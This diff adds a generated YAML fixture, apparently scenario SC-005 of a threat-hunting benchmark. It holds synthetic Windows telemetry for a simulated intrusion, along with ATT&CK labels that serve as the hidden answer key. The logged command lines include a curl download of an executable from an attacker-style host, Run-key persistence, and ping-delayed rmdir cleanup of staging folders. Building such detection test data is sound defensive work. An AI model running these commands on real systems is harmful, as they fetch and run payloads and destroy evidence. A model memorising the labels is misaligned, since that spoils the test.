@@ -1,0 +1,850 @@
+# SC-005 — eventos de la cadena de ataque
+#
+# 🔒 ARCHIVO AISLADO (SPEC §4.2.4 / scenarios/ISOLATION.md)
+# Solo lo lee el motor de queries. El orquestador NO puede abrirlo:
+# los campos `attck` y `chain_step` son la clave de corrección.
+#
+# Generado por generate.py (semilla fija 5005). No editar a mano.
+
+- id: evt-0001
+  ts: '2026-11-24T08:02:14Z'
+  type: process_creation
+  host: RRHH-PC-07
+  user: ACME\f.ortega
+  parent:
+    image: C:\Windows\explorer.exe
+    pid: 4404
+  process:
+    image: C:\Windows\System32\wscript.exe
+    pid: 4096
+    cmdline: wscript.exe //B C:\Windows\System32\logon_rrhh.vbs
+  integrity: Medium
+  hashes:
+    sha256: 145dc5c87bfc5e7c1403d730b38b307ce7de585dbcbe043a2f143e3d0db53e2a
+- id: evt-0010
+  ts: '2026-11-24T08:47:12Z'
+  type: process_creation
+  host: RRHH-PC-07
+  user: ACME\f.ortega
+  parent:
+    image: C:\Windows\explorer.exe
+    pid: 4404
+  process:
+    image: C:\Windows\System32\wscript.exe
+    pid: 5016
+    cmdline: wscript.exe //B C:\Users\f.ortega\Downloads\Informe_Anual_2026.vbs
+  integrity: Medium
+  hashes:
+    sha256: 145dc5c87bfc5e7c1403d730b38b307ce7de585dbcbe043a2f143e3d0db53e2a
+  attck:
+  - T1566.001
+  chain_step: 1
+- id: evt-0015
+  ts: '2026-11-24T08:47:22Z'
+  type: process_creation
+  host: RRHH-PC-07
+  user: ACME\f.ortega
+  parent:
+    image: C:\Windows\System32\wscript.exe
+    pid: 5016
+  process:
+    image: C:\Windows\System32\cmd.exe
+    pid: 5124
+    cmdline: cmd.exe /c curl -sS -o "C:\Users\f.ortega\AppData\Local\Temp\stg_0847\ins_084726.exe" https://dl.syncdocs-cloud.net/d/inst
+  integrity: Medium
+  hashes:
+    sha256: e8a3f7f3ec35492ea096aec4bb16dda2d3195ac7a6df3a8aba06b4a740e77eba
+  attck:
+  - T1105
+  chain_step: 2
+- id: evt-0014
+  ts: '2026-11-24T08:47:24Z'
+  type: dns_query
+  host: RRHH-PC-07
+  user: ACME\f.ortega
+  parent:
+    image: C:\Windows\System32\wscript.exe
+    pid: 5016
+  process:
+    image: C:\Windows\System32\cmd.exe
+    pid: 5124
+    cmdline: cmd.exe /c curl -sS -o "C:\Users\f.ortega\AppData\Local\Temp\stg_0847\ins_084726.exe" https://dl.syncdocs-cloud.net/d/inst
+  query: dl.syncdocs-cloud.net
+  answer: 203.0.113.66
+  record_type: A
+  integrity: Medium
+  hashes:
+    sha256: e8a3f7f3ec35492ea096aec4bb16dda2d3195ac7a6df3a8aba06b4a740e77eba
+- id: evt-0016
+  ts: '2026-11-24T08:47:26Z'
+  type: network_connection
+  host: RRHH-PC-07
+  user: ACME\f.ortega
+  parent:
+    image: C:\Windows\System32\wscript.exe
+    pid: 5016
+  process:
+    image: C:\Windows\System32\cmd.exe
+    pid: 5124
+    cmdline: cmd.exe /c curl -sS -o "C:\Users\f.ortega\AppData\Local\Temp\stg_0847\ins_084726.exe" https://dl.syncdocs-cloud.net/d/inst
+  dst:
+    ip: 203.0.113.66
+    port: 443
+    hostname: dl.syncdocs-cloud.net
+  protocol: tcp
+  direction: outbound
+  bytes_sent: 312
+  integrity: Medium
+  hashes:
+    sha256: e8a3f7f3ec35492ea096aec4bb16dda2d3195ac7a6df3a8aba06b4a740e77eba
+  attck:
+  - T1105
+- id: evt-0020
+  ts: '2026-11-24T08:47:31Z'
+  type: file_create
+  host: RRHH-PC-07
+  user: ACME\f.ortega
+  parent:
+    image: C:\Windows\System32\wscript.exe
+    pid: 5016
+  process:
+    image: C:\Windows\System32\cmd.exe
+    pid: 5124
+    cmdline: cmd.exe /c curl -sS -o "C:\Users\f.ortega\AppData\Local\Temp\stg_0847\ins_084726.exe" https://dl.syncdocs-cloud.net/d/inst
+  file:
+    path: C:\Users\f.ortega\AppData\Local\Temp\stg_0847\ins_084726.exe
+    name: ins_084726.exe
+  integrity: Medium
+  hashes:
+    sha256: c728e004a29155c71e8f8595527a07ebec905b061b10d584af8b8439acf3ed92
+  attck:
+  - T1105
+- id: evt-0025
+  ts: '2026-11-24T08:47:44Z'
+  type: process_creation
+  host: RRHH-PC-07
+  user: ACME\f.ortega
+  parent:
+    image: C:\Windows\System32\wscript.exe
+    pid: 5016
+  process:
+    image: C:\Users\f.ortega\AppData\Local\Temp\stg_0847\ins_084726.exe
+    pid: 5232
+    cmdline: '"C:\Users\f.ortega\AppData\Local\Temp\stg_0847\ins_084726.exe" --install --silent'
+  integrity: Medium
+  hashes:
+    sha256: c728e004a29155c71e8f8595527a07ebec905b061b10d584af8b8439acf3ed92
+  attck:
+  - T1059.007
+  chain_step: 3
+- id: evt-0030
+  ts: '2026-11-24T08:47:58Z'
+  type: file_create
+  host: RRHH-PC-07
+  user: ACME\f.ortega
+  parent:
+    image: C:\Windows\System32\wscript.exe
+    pid: 5016
+  process:
+    image: C:\Users\f.ortega\AppData\Local\Temp\stg_0847\ins_084726.exe
+    pid: 5232
+    cmdline: '"C:\Users\f.ortega\AppData\Local\Temp\stg_0847\ins_084726.exe" --install --silent'
+  file:
+    path: C:\Users\f.ortega\AppData\Local\SyncDocs\syncdocs.exe
+    name: syncdocs.exe
+  integrity: Medium
+  hashes:
+    sha256: c728e004a29155c71e8f8595527a07ebec905b061b10d584af8b8439acf3ed92
+  attck:
+  - T1105
+- id: evt-0035
+  ts: '2026-11-24T08:48:10Z'
+  type: registry_set
+  host: RRHH-PC-07
+  user: ACME\f.ortega
+  parent:
+    image: C:\Windows\System32\wscript.exe
+    pid: 5016
+  process:
+    image: C:\Users\f.ortega\AppData\Local\Temp\stg_0847\ins_084726.exe
+    pid: 5232
+    cmdline: '"C:\Users\f.ortega\AppData\Local\Temp\stg_0847\ins_084726.exe" --install --silent'
+  registry:
+    key: HKCU\Software\Microsoft\Windows\CurrentVersion\Run
+    value: SyncDocsUpdate
+    data: C:\Users\f.ortega\AppData\Local\SyncDocs\syncdocs.exe
+  integrity: Medium
+  hashes:
+    sha256: c728e004a29155c71e8f8595527a07ebec905b061b10d584af8b8439acf3ed92
+  attck:
+  - T1547.001
+  chain_step: 4
+- id: evt-0038
+  ts: '2026-11-24T08:48:22Z'
+  type: process_creation
+  host: RRHH-PC-07
+  user: ACME\f.ortega
+  parent:
+    image: C:\Windows\System32\wscript.exe
+    pid: 5016
+  process:
+    image: C:\Users\f.ortega\AppData\Local\SyncDocs\syncdocs.exe
+    pid: 5340
+    cmdline: '"C:\Users\f.ortega\AppData\Local\SyncDocs\syncdocs.exe" --silent --background'
+  integrity: Medium
+  hashes:
+    sha256: c728e004a29155c71e8f8595527a07ebec905b061b10d584af8b8439acf3ed92
+  attck:
+  - T1059.007
+- id: evt-0040
+  ts: '2026-11-24T08:49:05Z'
+  type: dns_query
+  host: RRHH-PC-07
+  user: ACME\f.ortega
+  parent:
+    image: C:\Windows\System32\wscript.exe
+    pid: 5016
+  process:
+    image: C:\Users\f.ortega\AppData\Local\SyncDocs\syncdocs.exe
+    pid: 5340
+    cmdline: '"C:\Users\f.ortega\AppData\Local\SyncDocs\syncdocs.exe" --silent --background'
+  query: dl.syncdocs-cloud.net
+  answer: 203.0.113.66
+  record_type: A
+  integrity: Medium
+  hashes:
+    sha256: c728e004a29155c71e8f8595527a07ebec905b061b10d584af8b8439acf3ed92
+- id: evt-0045
+  ts: '2026-11-24T08:49:11Z'
+  type: network_connection
+  host: RRHH-PC-07
+  user: ACME\f.ortega
+  parent:
+    image: C:\Windows\System32\wscript.exe
+    pid: 5016
+  process:
+    image: C:\Users\f.ortega\AppData\Local\SyncDocs\syncdocs.exe
+    pid: 5340
+    cmdline: '"C:\Users\f.ortega\AppData\Local\SyncDocs\syncdocs.exe" --silent --background'
+  dst:
+    ip: 203.0.113.66
+    port: 443
+    hostname: dl.syncdocs-cloud.net
+  protocol: tcp
+  direction: outbound
+  bytes_sent: 519
+  integrity: Medium
+  hashes:
+    sha256: c728e004a29155c71e8f8595527a07ebec905b061b10d584af8b8439acf3ed92
+  attck:
+  - T1071.001
+  chain_step: 5
+- id: evt-0500
+  ts: '2026-11-24T09:44:03Z'
+  type: network_connection
+  host: RRHH-PC-07
+  user: ACME\f.ortega
+  parent:
+    image: C:\Windows\System32\wscript.exe
+    pid: 5016
+  process:
+    image: C:\Users\f.ortega\AppData\Local\SyncDocs\syncdocs.exe
+    pid: 5340
+    cmdline: '"C:\Users\f.ortega\AppData\Local\SyncDocs\syncdocs.exe" --silent --background'
+  dst:
+    ip: 203.0.113.66
+    port: 443
+    hostname: dl.syncdocs-cloud.net
+  protocol: tcp
+  direction: outbound
+  bytes_sent: 376
+  integrity: Medium
+  hashes:
+    sha256: c728e004a29155c71e8f8595527a07ebec905b061b10d584af8b8439acf3ed92
+  attck:
+  - T1071.001
+- id: evt-0501
+  ts: '2026-11-24T10:25:03Z'
+  type: network_connection
+  host: RRHH-PC-07
+  user: ACME\f.ortega
+  parent:
+    image: C:\Windows\System32\wscript.exe
+    pid: 5016
+  process:
+    image: C:\Users\f.ortega\AppData\Local\SyncDocs\syncdocs.exe
+    pid: 5340
+    cmdline: '"C:\Users\f.ortega\AppData\Local\SyncDocs\syncdocs.exe" --silent --background'
+  dst:
+    ip: 203.0.113.66
+    port: 443
+    hostname: dl.syncdocs-cloud.net
+  protocol: tcp
+  direction: outbound
+  bytes_sent: 390
+  integrity: Medium
+  hashes:
+    sha256: c728e004a29155c71e8f8595527a07ebec905b061b10d584af8b8439acf3ed92
+  attck:
+  - T1071.001
+- id: evt-0600
+  ts: '2026-11-24T11:20:14Z'
+  type: process_creation
+  host: RRHH-PC-07
+  user: ACME\f.ortega
+  parent:
+    image: C:\Users\f.ortega\AppData\Local\SyncDocs\syncdocs.exe
+    pid: 5340
+  process:
+    image: C:\Windows\System32\cmd.exe
+    pid: 7168
+    cmdline: cmd.exe /c ping -n 4 127.0.0.1 >nul & rmdir /s /q "C:\Users\f.ortega\AppData\Local\Temp\stg_0847"
+  integrity: Medium
+  hashes:
+    sha256: e8a3f7f3ec35492ea096aec4bb16dda2d3195ac7a6df3a8aba06b4a740e77eba
+  attck:
+  - T1070.004
+  chain_step: 6
+- id: evt-0502
+  ts: '2026-11-24T11:31:03Z'
+  type: network_connection
+  host: RRHH-PC-07
+  user: ACME\f.ortega
+  parent:
+    image: C:\Windows\System32\wscript.exe
+    pid: 5016
+  process:
+    image: C:\Users\f.ortega\AppData\Local\SyncDocs\syncdocs.exe
+    pid: 5340
+    cmdline: '"C:\Users\f.ortega\AppData\Local\SyncDocs\syncdocs.exe" --silent --background'
+  dst:
+    ip: 203.0.113.66
+    port: 443
+    hostname: dl.syncdocs-cloud.net
+  protocol: tcp
+  direction: outbound
+  bytes_sent: 528
+  integrity: Medium
+  hashes:
+    sha256: c728e004a29155c71e8f8595527a07ebec905b061b10d584af8b8439acf3ed92
+  attck:
+  - T1071.001
+- id: evt-0503
+  ts: '2026-11-24T12:30:03Z'
+  type: network_connection
+  host: RRHH-PC-07
+  user: ACME\f.ortega
+  parent:
+    image: C:\Windows\System32\wscript.exe
+    pid: 5016
+  process:
+    image: C:\Users\f.ortega\AppData\Local\SyncDocs\syncdocs.exe
+    pid: 5340
+    cmdline: '"C:\Users\f.ortega\AppData\Local\SyncDocs\syncdocs.exe" --silent --background'
+  dst:
+    ip: 203.0.113.66
+    port: 443
+    hostname: dl.syncdocs-cloud.net
+  protocol: tcp
+  direction: outbound
+  bytes_sent: 419
+  integrity: Medium
+  hashes:
+    sha256: c728e004a29155c71e8f8595527a07ebec905b061b10d584af8b8439acf3ed92
+  attck:
+  - T1071.001
+- id: evt-0504
+  ts: '2026-11-24T13:19:03Z'
+  type: network_connection
+  host: RRHH-PC-07
+  user: ACME\f.ortega
+  parent:
+    image: C:\Windows\System32\wscript.exe
+    pid: 5016
+  process:
+    image: C:\Users\f.ortega\AppData\Local\SyncDocs\syncdocs.exe
+    pid: 5340
+    cmdline: '"C:\Users\f.ortega\AppData\Local\SyncDocs\syncdocs.exe" --silent --background'
+  dst:
+    ip: 203.0.113.66
+    port: 443
+    hostname: dl.syncdocs-cloud.net
+  protocol: tcp
+  direction: outbound
+  bytes_sent: 325
+  integrity: Medium
+  hashes:
+    sha256: c728e004a29155c71e8f8595527a07ebec905b061b10d584af8b8439acf3ed92
+  attck:
+  - T1071.001
+- id: evt-0610
+  ts: '2026-11-24T13:52:03Z'
+  type: dns_query
+  host: RRHH-PC-07
+  user: ACME\f.ortega
+  parent:
+    image: C:\Windows\System32\wscript.exe
+    pid: 5016
+  process:
+    image: C:\Users\f.ortega\AppData\Local\SyncDocs\syncdocs.exe
+    pid: 5340
+    cmdline: '"C:\Users\f.ortega\AppData\Local\SyncDocs\syncdocs.exe" --silent --background'
+  query: dl.syncdocs-cloud.net
+  answer: 203.0.113.66
+  record_type: A
+  integrity: Medium
+  hashes:
+    sha256: c728e004a29155c71e8f8595527a07ebec905b061b10d584af8b8439acf3ed92
+- id: evt-0611
+  ts: '2026-11-24T13:52:07Z'
+  type: network_connection
+  host: RRHH-PC-07
+  user: ACME\f.ortega
+  parent:
+    image: C:\Windows\System32\wscript.exe
+    pid: 5016
+  process:
+    image: C:\Users\f.ortega\AppData\Local\SyncDocs\syncdocs.exe
+    pid: 5340
+    cmdline: '"C:\Users\f.ortega\AppData\Local\SyncDocs\syncdocs.exe" --silent --background'
+  dst:
+    ip: 203.0.113.66
+    port: 443
+    hostname: dl.syncdocs-cloud.net
+  protocol: tcp
+  direction: outbound
+  bytes_sent: 434
+  integrity: Medium
+  hashes:
+    sha256: c728e004a29155c71e8f8595527a07ebec905b061b10d584af8b8439acf3ed92
+  attck:
+  - T1105
+- id: evt-0612
+  ts: '2026-11-24T13:52:11Z'
+  type: file_create
+  host: RRHH-PC-07
+  user: ACME\f.ortega
+  parent:
+    image: C:\Windows\System32\wscript.exe
+    pid: 5016
+  process:
+    image: C:\Users\f.ortega\AppData\Local\SyncDocs\syncdocs.exe
+    pid: 5340
+    cmdline: '"C:\Users\f.ortega\AppData\Local\SyncDocs\syncdocs.exe" --silent --background'
+  file:
+    path: C:\Users\f.ortega\AppData\Local\Temp\stg_1352\ins_135226.exe
+    name: ins_135226.exe
+  integrity: Medium
+  hashes:
+    sha256: c728e004a29155c71e8f8595527a07ebec905b061b10d584af8b8439acf3ed92
+  attck:
+  - T1105
+- id: evt-0613
+  ts: '2026-11-24T13:52:19Z'
+  type: process_creation
+  host: RRHH-PC-07
+  user: ACME\f.ortega
+  parent:
+    image: C:\Users\f.ortega\AppData\Local\SyncDocs\syncdocs.exe
+    pid: 5340
+  process:
+    image: C:\Users\f.ortega\AppData\Local\Temp\stg_1352\ins_135226.exe
+    pid: 6144
+    cmdline: '"C:\Users\f.ortega\AppData\Local\Temp\stg_1352\ins_135226.exe" --silent'
+  integrity: Medium
+  hashes:
+    sha256: c728e004a29155c71e8f8595527a07ebec905b061b10d584af8b8439acf3ed92
+  attck:
+  - T1059.007
+- id: evt-0614
+  ts: '2026-11-24T13:52:26Z'
+  type: registry_set
+  host: RRHH-PC-07
+  user: ACME\f.ortega
+  parent:
+    image: C:\Users\f.ortega\AppData\Local\SyncDocs\syncdocs.exe
+    pid: 5340
+  process:
+    image: C:\Users\f.ortega\AppData\Local\Temp\stg_1352\ins_135226.exe
+    pid: 6144
+    cmdline: '"C:\Users\f.ortega\AppData\Local\Temp\stg_1352\ins_135226.exe" --silent'
+  registry:
+    key: HKCU\Software\Microsoft\Windows\CurrentVersion\Run
+    value: SyncDocsUpdate
+    data: C:\Users\f.ortega\AppData\Local\SyncDocs\syncdocs.exe
+  integrity: Medium
+  hashes:
+    sha256: c728e004a29155c71e8f8595527a07ebec905b061b10d584af8b8439acf3ed92
+  attck:
+  - T1547.001
+- id: evt-0620
+  ts: '2026-11-24T13:55:41Z'
+  type: process_creation
+  host: RRHH-PC-07
+  user: ACME\f.ortega
+  parent:
+    image: C:\Users\f.ortega\AppData\Local\SyncDocs\syncdocs.exe
+    pid: 5340
+  process:
+    image: C:\Windows\System32\cmd.exe
+    pid: 7424
+    cmdline: cmd.exe /c ping -n 7 127.0.0.1 >nul & rmdir /s /q "C:\Users\f.ortega\AppData\Local\Temp\stg_1352"
+  integrity: Medium
+  hashes:
+    sha256: e8a3f7f3ec35492ea096aec4bb16dda2d3195ac7a6df3a8aba06b4a740e77eba
+  attck:
+  - T1070.004
+- id: evt-0505
+  ts: '2026-11-24T14:08:03Z'
+  type: network_connection
+  host: RRHH-PC-07
+  user: ACME\f.ortega
+  parent:
+    image: C:\Windows\System32\wscript.exe
+    pid: 5016
+  process:
+    image: C:\Users\f.ortega\AppData\Local\SyncDocs\syncdocs.exe
+    pid: 5340
+    cmdline: '"C:\Users\f.ortega\AppData\Local\SyncDocs\syncdocs.exe" --silent --background'
+  dst:
+    ip: 203.0.113.66
+    port: 443
+    hostname: dl.syncdocs-cloud.net
+  protocol: tcp
+  direction: outbound
+  bytes_sent: 315
+  integrity: Medium
+  hashes:
+    sha256: c728e004a29155c71e8f8595527a07ebec905b061b10d584af8b8439acf3ed92
+  attck:
+  - T1071.001
+- id: evt-0506
+  ts: '2026-11-24T14:50:03Z'
+  type: network_connection
+  host: RRHH-PC-07
+  user: ACME\f.ortega
+  parent:
+    image: C:\Windows\System32\wscript.exe
+    pid: 5016
+  process:
+    image: C:\Users\f.ortega\AppData\Local\SyncDocs\syncdocs.exe
+    pid: 5340
+    cmdline: '"C:\Users\f.ortega\AppData\Local\SyncDocs\syncdocs.exe" --silent --background'
+  dst:
+    ip: 203.0.113.66
+    port: 443
+    hostname: dl.syncdocs-cloud.net
+  protocol: tcp
+  direction: outbound
+  bytes_sent: 647
+  integrity: Medium
+  hashes:
+    sha256: c728e004a29155c71e8f8595527a07ebec905b061b10d584af8b8439acf3ed92
+  attck:
+  - T1071.001
+- id: evt-0507
+  ts: '2026-11-24T15:38:03Z'
+  type: network_connection
+  host: RRHH-PC-07
+  user: ACME\f.ortega
+  parent:
+    image: C:\Windows\System32\wscript.exe
+    pid: 5016
+  process:
+    image: C:\Users\f.ortega\AppData\Local\SyncDocs\syncdocs.exe
+    pid: 5340
+    cmdline: '"C:\Users\f.ortega\AppData\Local\SyncDocs\syncdocs.exe" --silent --background'
+  dst:
+    ip: 203.0.113.66
+    port: 443
+    hostname: dl.syncdocs-cloud.net
+  protocol: tcp
+  direction: outbound
+  bytes_sent: 578
+  integrity: Medium
+  hashes:
+    sha256: c728e004a29155c71e8f8595527a07ebec905b061b10d584af8b8439acf3ed92
+  attck:
+  - T1071.001
+- id: evt-0508
+  ts: '2026-11-24T16:18:03Z'
+  type: network_connection
+  host: RRHH-PC-07
+  user: ACME\f.ortega
+  parent:
+    image: C:\Windows\System32\wscript.exe
+    pid: 5016
+  process:
+    image: C:\Users\f.ortega\AppData\Local\SyncDocs\syncdocs.exe
+    pid: 5340
+    cmdline: '"C:\Users\f.ortega\AppData\Local\SyncDocs\syncdocs.exe" --silent --background'
+  dst:
+    ip: 203.0.113.66
+    port: 443
+    hostname: dl.syncdocs-cloud.net
+  protocol: tcp
+  direction: outbound
+  bytes_sent: 702
+  integrity: Medium
+  hashes:
+    sha256: c728e004a29155c71e8f8595527a07ebec905b061b10d584af8b8439acf3ed92
+  attck:
+  - T1071.001
+- id: evt-0630
+  ts: '2026-11-24T16:27:05Z'
+  type: dns_query
+  host: RRHH-PC-07
+  user: ACME\f.ortega
+  parent:
+    image: C:\Windows\System32\wscript.exe
+    pid: 5016
+  process:
+    image: C:\Users\f.ortega\AppData\Local\SyncDocs\syncdocs.exe
+    pid: 5340
+    cmdline: '"C:\Users\f.ortega\AppData\Local\SyncDocs\syncdocs.exe" --silent --background'
+  query: dl.syncdocs-cloud.net
+  answer: 203.0.113.66
+  record_type: A
+  integrity: Medium
+  hashes:
+    sha256: c728e004a29155c71e8f8595527a07ebec905b061b10d584af8b8439acf3ed92
+- id: evt-0631
+  ts: '2026-11-24T16:27:09Z'
+  type: network_connection
+  host: RRHH-PC-07
+  user: ACME\f.ortega
+  parent:
+    image: C:\Windows\System32\wscript.exe
+    pid: 5016
+  process:
+    image: C:\Users\f.ortega\AppData\Local\SyncDocs\syncdocs.exe
+    pid: 5340
+    cmdline: '"C:\Users\f.ortega\AppData\Local\SyncDocs\syncdocs.exe" --silent --background'
+  dst:
+    ip: 203.0.113.66
+    port: 443
+    hostname: dl.syncdocs-cloud.net
+  protocol: tcp
+  direction: outbound
+  bytes_sent: 303
+  integrity: Medium
+  hashes:
+    sha256: c728e004a29155c71e8f8595527a07ebec905b061b10d584af8b8439acf3ed92
+  attck:
+  - T1105
+- id: evt-0632
+  ts: '2026-11-24T16:27:14Z'
+  type: file_create
+  host: RRHH-PC-07
+  user: ACME\f.ortega
+  parent:
+    image: C:\Windows\System32\wscript.exe
+    pid: 5016
+  process:
+    image: C:\Users\f.ortega\AppData\Local\SyncDocs\syncdocs.exe
+    pid: 5340
+    cmdline: '"C:\Users\f.ortega\AppData\Local\SyncDocs\syncdocs.exe" --silent --background'
+  file:
+    path: C:\Users\f.ortega\AppData\Local\Temp\stg_1627\ins_162726.exe
+    name: ins_162726.exe
+  integrity: Medium
+  hashes:
+    sha256: c728e004a29155c71e8f8595527a07ebec905b061b10d584af8b8439acf3ed92
+  attck:
+  - T1105
+- id: evt-0633
+  ts: '2026-11-24T16:27:22Z'
+  type: process_creation
+  host: RRHH-PC-07
+  user: ACME\f.ortega
+  parent:
+    image: C:\Users\f.ortega\AppData\Local\SyncDocs\syncdocs.exe
+    pid: 5340
+  process:
+    image: C:\Users\f.ortega\AppData\Local\Temp\stg_1627\ins_162726.exe
+    pid: 6400
+    cmdline: '"C:\Users\f.ortega\AppData\Local\Temp\stg_1627\ins_162726.exe" --silent'
+  integrity: Medium
+  hashes:
+    sha256: c728e004a29155c71e8f8595527a07ebec905b061b10d584af8b8439acf3ed92
+  attck:
+  - T1059.007
+- id: evt-0634
+  ts: '2026-11-24T16:27:29Z'
+  type: registry_set
+  host: RRHH-PC-07
+  user: ACME\f.ortega
+  parent:
+    image: C:\Users\f.ortega\AppData\Local\SyncDocs\syncdocs.exe
+    pid: 5340
+  process:
+    image: C:\Users\f.ortega\AppData\Local\Temp\stg_1627\ins_162726.exe
+    pid: 6400
+    cmdline: '"C:\Users\f.ortega\AppData\Local\Temp\stg_1627\ins_162726.exe" --silent'
+  registry:
+    key: HKCU\Software\Microsoft\Windows\CurrentVersion\Run
+    value: SyncDocsUpdate
+    data: C:\Users\f.ortega\AppData\Local\SyncDocs\syncdocs.exe
+  integrity: Medium
+  hashes:
+    sha256: c728e004a29155c71e8f8595527a07ebec905b061b10d584af8b8439acf3ed92
+  attck:
+  - T1547.001
+- id: evt-0640
+  ts: '2026-11-24T16:30:09Z'
+  type: process_creation
+  host: RRHH-PC-07
+  user: ACME\f.ortega
+  parent:
+    image: C:\Users\f.ortega\AppData\Local\SyncDocs\syncdocs.exe
+    pid: 5340
+  process:
+    image: C:\Windows\System32\cmd.exe
+    pid: 7680
+    cmdline: cmd.exe /c ping -n 5 127.0.0.1 >nul & rmdir /s /q "C:\Users\f.ortega\AppData\Local\Temp\stg_1627"
+  integrity: Medium
+  hashes:
+    sha256: e8a3f7f3ec35492ea096aec4bb16dda2d3195ac7a6df3a8aba06b4a740e77eba
+  attck:
+  - T1070.004
+- id: evt-0509
+  ts: '2026-11-24T17:02:03Z'
+  type: network_connection
+  host: RRHH-PC-07
+  user: ACME\f.ortega
+  parent:
+    image: C:\Windows\System32\wscript.exe
+    pid: 5016
+  process:
+    image: C:\Users\f.ortega\AppData\Local\SyncDocs\syncdocs.exe
+    pid: 5340
+    cmdline: '"C:\Users\f.ortega\AppData\Local\SyncDocs\syncdocs.exe" --silent --background'
+  dst:
+    ip: 203.0.113.66
+    port: 443
+    hostname: dl.syncdocs-cloud.net
+  protocol: tcp
+  direction: outbound
+  bytes_sent: 350
+  integrity: Medium
+  hashes:
+    sha256: c728e004a29155c71e8f8595527a07ebec905b061b10d584af8b8439acf3ed92
+  attck:
+  - T1071.001
+- id: evt-0650
+  ts: '2026-11-24T19:02:08Z'
+  type: dns_query
+  host: RRHH-PC-07
+  user: ACME\f.ortega
+  parent:
+    image: C:\Windows\System32\wscript.exe
+    pid: 5016
+  process:
+    image: C:\Users\f.ortega\AppData\Local\SyncDocs\syncdocs.exe
+    pid: 5340
+    cmdline: '"C:\Users\f.ortega\AppData\Local\SyncDocs\syncdocs.exe" --silent --background'
+  query: dl.syncdocs-cloud.net
+  answer: 203.0.113.66
+  record_type: A
+  integrity: Medium
+  hashes:
+    sha256: c728e004a29155c71e8f8595527a07ebec905b061b10d584af8b8439acf3ed92
+- id: evt-0651
+  ts: '2026-11-24T19:02:12Z'
+  type: network_connection
+  host: RRHH-PC-07
+  user: ACME\f.ortega
+  parent:
+    image: C:\Windows\System32\wscript.exe
+    pid: 5016
+  process:
+    image: C:\Users\f.ortega\AppData\Local\SyncDocs\syncdocs.exe
+    pid: 5340
+    cmdline: '"C:\Users\f.ortega\AppData\Local\SyncDocs\syncdocs.exe" --silent --background'
+  dst:
+    ip: 203.0.113.66
+    port: 443
+    hostname: dl.syncdocs-cloud.net
+  protocol: tcp
+  direction: outbound
+  bytes_sent: 652
+  integrity: Medium
+  hashes:
+    sha256: c728e004a29155c71e8f8595527a07ebec905b061b10d584af8b8439acf3ed92
+  attck:
+  - T1105
+- id: evt-0652
+  ts: '2026-11-24T19:02:17Z'
+  type: file_create
+  host: RRHH-PC-07
+  user: ACME\f.ortega
+  parent:
+    image: C:\Windows\System32\wscript.exe
+    pid: 5016
+  process:
+    image: C:\Users\f.ortega\AppData\Local\SyncDocs\syncdocs.exe
+    pid: 5340
+    cmdline: '"C:\Users\f.ortega\AppData\Local\SyncDocs\syncdocs.exe" --silent --background'
+  file:
+    path: C:\Users\f.ortega\AppData\Local\Temp\stg_1902\ins_190226.exe
+    name: ins_190226.exe
+  integrity: Medium
+  hashes:
+    sha256: c728e004a29155c71e8f8595527a07ebec905b061b10d584af8b8439acf3ed92
+  attck:
+  - T1105
+- id: evt-0653
+  ts: '2026-11-24T19:02:25Z'
+  type: process_creation
+  host: RRHH-PC-07
+  user: ACME\f.ortega
+  parent:
+    image: C:\Users\f.ortega\AppData\Local\SyncDocs\syncdocs.exe
+    pid: 5340
+  process:
+    image: C:\Users\f.ortega\AppData\Local\Temp\stg_1902\ins_190226.exe
+    pid: 6656
+    cmdline: '"C:\Users\f.ortega\AppData\Local\Temp\stg_1902\ins_190226.exe" --silent'
+  integrity: Medium
+  hashes:
+    sha256: c728e004a29155c71e8f8595527a07ebec905b061b10d584af8b8439acf3ed92
+  attck:
+  - T1059.007
+- id: evt-0654
+  ts: '2026-11-24T19:02:31Z'
+  type: registry_set
+  host: RRHH-PC-07
+  user: ACME\f.ortega
+  parent:
+    image: C:\Users\f.ortega\AppData\Local\SyncDocs\syncdocs.exe
+    pid: 5340
+  process:
+    image: C:\Users\f.ortega\AppData\Local\Temp\stg_1902\ins_190226.exe
+    pid: 6656
+    cmdline: '"C:\Users\f.ortega\AppData\Local\Temp\stg_1902\ins_190226.exe" --silent'
+  registry:
+    key: HKCU\Software\Microsoft\Windows\CurrentVersion\Run
+    value: SyncDocsUpdate
+    data: C:\Users\f.ortega\AppData\Local\SyncDocs\syncdocs.exe
+  integrity: Medium
+  hashes:
+    sha256: c728e004a29155c71e8f8595527a07ebec905b061b10d584af8b8439acf3ed92
+  attck:
+  - T1547.001
+- id: evt-0660
+  ts: '2026-11-24T19:05:33Z'
+  type: process_creation
+  host: RRHH-PC-07
+  user: ACME\f.ortega
+  parent:
+    image: C:\Users\f.ortega\AppData\Local\SyncDocs\syncdocs.exe
+    pid: 5340
+  process:
+    image: C:\Windows\System32\cmd.exe
+    pid: 7936
+    cmdline: cmd.exe /c ping -n 9 127.0.0.1 >nul & rmdir /s /q "C:\Users\f.ortega\AppData\Local\Temp\stg_1902"
+  integrity: Medium
+  hashes:
+    sha256: e8a3f7f3ec35492ea096aec4bb16dda2d3195ac7a6df3a8aba06b4a740e77eba
+  attck:
+  - T1070.004
